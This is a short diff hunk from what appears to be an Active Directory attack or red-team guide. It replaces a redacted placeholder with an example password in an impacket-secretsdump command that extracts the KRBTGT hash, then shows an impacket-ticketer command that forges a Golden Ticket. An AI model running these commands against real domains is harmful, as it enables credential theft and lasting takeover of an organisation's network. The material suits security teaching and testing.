@@ -249,7 +249,7 @@ host remediation. They require domain admin or equivalent privileges.
 
 ```bash
 # Extract the KRBTGT hash
-impacket-secretsdump -just-dc-user krbtgt corp.local/admin:<EMAIL-REDACTED>
+impacket-secretsdump -just-dc-user krbtgt corp.local/admin:Password1@dc01.corp.local
 
 # Forge a Golden Ticket (valid for any service in the domain)
 impacket-ticketer -nthash <KRBTGT_HASH> -domain-sid S-1-5-21-XXXXXXXXXX -domain corp.local administrator
